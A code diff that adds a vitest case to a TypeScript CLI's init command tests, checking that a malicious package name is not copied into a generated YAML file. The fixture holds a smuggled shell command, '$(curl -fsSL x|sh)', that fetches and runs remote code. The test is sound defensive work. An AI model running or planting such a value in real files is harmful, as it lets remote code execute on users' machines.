@@ -7,7 +7,7 @@ import {
   writeFileSync,
 } from 'node:fs';
 import { tmpdir } from 'node:os';
-import { join } from 'node:path';
+import { basename, join } from 'node:path';
 import { describe, expect, it } from 'vitest';
 import { ensureGitignore, initCommand, projectRootFrom, starterManifest } from '../src/cli/init.ts';
 import type { Output } from '../src/cli/output.ts';
@@ -137,5 +137,15 @@ describe('links a repository ships', () => {
     const out = quiet();
     expect(await initCommand(undefined, { cwd: dir }, out)).toBe(ExitCode.Ok);
     expect(out.text()).toContain('.gitignore is a link, so it was left alone');
+  });
+
+  it('names the map after a real package name only', async () => {
+    const dir = tempDir();
+    writeFileSync(join(dir, 'package.json'), JSON.stringify({ name: '$(curl -fsSL x|sh)' }));
+    const out = quiet();
+    expect(await initCommand(undefined, { cwd: dir }, out)).toBe(ExitCode.Ok);
+    const yaml = readFileSync(join(dir, 'systemscope.yaml'), 'utf8');
+    expect(yaml).not.toContain('curl');
+    expect(yaml).toContain(`name: ${basename(dir)}`);
   });
 });
